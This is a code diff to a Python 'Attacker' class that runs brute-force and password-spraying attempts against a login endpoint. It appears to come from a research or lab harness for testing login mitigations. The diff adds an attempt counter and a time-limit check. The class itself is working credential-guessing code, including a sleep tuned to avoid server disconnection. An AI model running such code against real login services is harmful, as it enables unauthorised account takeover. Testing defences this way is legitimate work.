@@ -1,4 +1,5 @@
 import time
+from datetime import datetime
 
 import requests
 
@@ -11,7 +12,7 @@ import os
 
 class Attacker:
     DEFAULT_MAX_ATTEMPTS = 50000
-    TIMEOUT = 2  # in hours TODO (EA) implement
+    TIMEOUT = 7200  # 2 hours in seconds 
     SLEEP_BETWEEN_ATTEMPTS = 0.0009  # needed so server doesn't disconnect from too high amount of requests
 
     def __init__(self, mitigations=MITIGATIONS, max_attempts=DEFAULT_MAX_ATTEMPTS, timeout=TIMEOUT,
@@ -20,6 +21,8 @@ class Attacker:
         self.max_attempts = max_attempts
         self.timeout = timeout
         self.login_endpoint = login_endpoint
+        self.attempts = 0
+        self.start_time = datetime.now()
 
     def attack(self, users_file, passwords_file, attack_type):
         if attack_type == BRUTE_FORCE:
@@ -32,7 +35,9 @@ class Attacker:
 
     def bf_user(self, username, password_list):
         result = False
-        for password in password_list[:self.max_attempts]:
+        for password in password_list:
+            self.check_limits()
+
             result = Login.attempt_login(username, password, self.login_endpoint, self.mitigations)
             time.sleep(self.SLEEP_BETWEEN_ATTEMPTS)
 
@@ -44,7 +49,9 @@ class Attacker:
 
     def spray_password(self, password, user_list):
         result = False
-        for username in user_list[:self.max_attempts]:
+        for username in user_list:
+            self.check_limits()
+
             result = Login.attempt_login(username, password, self.login_endpoint, self.mitigations)
             time.sleep(self.SLEEP_BETWEEN_ATTEMPTS)
 
@@ -86,6 +93,16 @@ class Attacker:
 
     def send_save_results_command(self):
         requests.post(SAVE_RESULTS_ENDPOINT, timeout=10)
+
+    def check_limits(self):
+        self.attempts += 1
+        if self.attempts >= self.max_attempts:
+            logger.critical("Too many attempts. Giving up.")
+            exit(1)
+        if (datetime.now() - self.start_time).total_seconds() > self.timeout:
+            logger.critical("Passed time limit")
+            exit(2)
+
 if __name__ == "__main__":
 
     PROJECT_ROOT = os.path.dirname(os.path.dirname(os.path.abspath(__file__)))
